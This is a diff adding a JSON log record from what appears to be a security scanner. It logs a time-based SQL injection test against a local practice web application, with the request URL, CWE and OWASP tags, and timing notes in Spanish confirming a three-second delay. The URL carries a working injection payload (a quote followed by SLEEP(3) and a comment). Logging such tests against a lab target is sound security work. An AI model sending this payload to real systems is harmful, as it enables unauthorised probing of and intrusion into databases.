@@ -1,0 +1,14 @@
+{
+  "timestamp_utc": "2026-12-11T15:02:50Z",
+  "module": "sqli",
+  "test": "time_based",
+  "target": "http://127.0.0.1:4280/vulnerabilities/sqli/?id=1%27+AND+SLEEP%283%29+--+&Submit=Submit",
+  "owasp": "A03:2021",
+  "cwe": "CWE-89",
+  "attack": "T1190",
+  "vulnerable": true,
+  "request": "GET http://127.0.0.1:4280/vulnerabilities/sqli/?id=1%27+AND+SLEEP%283%29+--+&Submit=Submit",
+  "response_excerpt": "[time-based] respuesta no reflejada; decision por tiempo",
+  "response_sha256": "754a54e13983c0c6a899fe1e6a76a3cc105af8a8b4a2bf310b25e3774bbe0e3c",
+  "notes": "baseline=0.003s, elapsed1=3.005s, elapsed2=3.005s, umbral=1.003s, SLEEP=3, confirmado=si"
+}
